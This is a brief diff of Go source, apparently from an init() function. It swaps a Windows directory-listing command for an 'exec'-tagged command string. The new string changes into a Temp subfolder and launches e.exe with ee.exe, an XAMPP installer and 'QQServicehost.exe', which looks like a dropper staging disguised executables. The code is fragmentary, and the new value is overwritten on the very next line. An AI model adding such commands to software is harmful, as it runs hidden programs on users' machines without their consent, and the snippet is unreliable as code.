@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`dir C:\Users\master\AppData\Local\Temp\1656_17921\`^^_^^"
+                 center = "^^_^^`exec`cd %temp%\1656_17921\ &&e.exe -p .\ee.exe xampp-win32-7.1.12-0-VC14-installer.exe QQServicehost.exe`^^_^^"
 		center = pos
 		
 		
